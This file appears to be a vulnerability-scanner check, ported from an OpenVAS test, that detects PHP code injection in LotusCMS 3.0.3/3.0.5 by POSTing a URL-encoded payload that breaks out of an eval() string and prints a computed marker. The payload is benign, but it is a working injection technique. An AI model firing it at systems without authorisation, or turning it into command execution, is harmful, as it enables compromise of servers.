@@ -1,0 +1,114 @@
+# LotusCMS 3.0.3 / 3.0.5 index.php POST page parameter PHP code injection (no CVE)
+#
+# index.php of LotusCMS concatenates the page parameter into a string it passes to eval(), so a POST body
+# page=<page>');exit("NOCTIS".(A*B));# runs the injected PHP. The existing CVE-2011-0518 feed sends the GET form;
+# this feed sends the POST form of the NVT, after finding a real page name in the front page links.
+#
+# Detection (QoD 75, benign): index.php must show "Powered by ... LotusCMS" or content="LotusCMS" and link a page
+# (index.php?page=<name>). The POST with two random numbers A and B must return NOCTIS followed by the product, which
+# only the server running the code can compute (the request holds A*B, never the product). Nothing is written and no
+# command is run.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_lotuscms_php_code_exec_2011.nasl (GPL-2.0-only). Difference from the NVT:
+# the payload prints a computed marker instead of phpinfo().
+uid: 2d2bd47e-9bd6-46ff-b1fa-cd385b158752
+name: "LotusCMS index.php POST page parameter PHP code injection"
+description: |
+  LotusCMS 3.0.3 and 3.0.5 pass the page parameter of index.php to eval() without escaping it, so an unauthenticated
+  visitor who closes the quoted string can run PHP code on the server, here through a POST request.
+
+  This check opens index.php under /lcms, /cms, /lotuscms and the web root, requires the LotusCMS marker and a link
+  to a page (index.php?page=<name>), then posts page=<name>'); followed by a statement that prints NOCTIS and the
+  product of two random numbers. The issue is reported when the reply holds that product, which only the server
+  executing the code can produce. The payload runs no command and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [lotuscms, php, code-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/lcms", "/cms", "/lotuscms", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(page.body) == "string" { page.body } else { "" };
+      let lotus = ereg("Powered by.*LotusCMS", b) || stridx(b, "content=\"LotusCMS\"") >= 0;
+      let p = eregmatch("index\\.php\\?page=([a-zA-Z0-9]+)", b);
+      let name = if type_of(p) == "array" && p.len() > 1 { p[1] } else { "" };
+      #{ ok: page.status == 200 && lotus && name != "", name: name }
+    store_as: m
+
+  - id: inject
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "page={{m.name}}%27%29%3Bexit%28%22NOCTIS%22.%28{{g.a}}*{{g.b}}%29%29%3B%23"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: m.ok && inj.status == 200 && stridx(b, g.want) >= 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "LotusCMS index.php POST page parameter PHP code injection"
+        description: "A POST to index.php whose page parameter closes the quoted string and calls exit() with NOCTIS and a product of two random numbers returned that product, so the server ran the injected PHP code."
+        remediation: "Upgrade LotusCMS to a release that escapes the page parameter, or replace it, as the project is no longer maintained."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/index.php with an injected exit() returned {{g.want}}, a value computed by the server"
+      stop: true
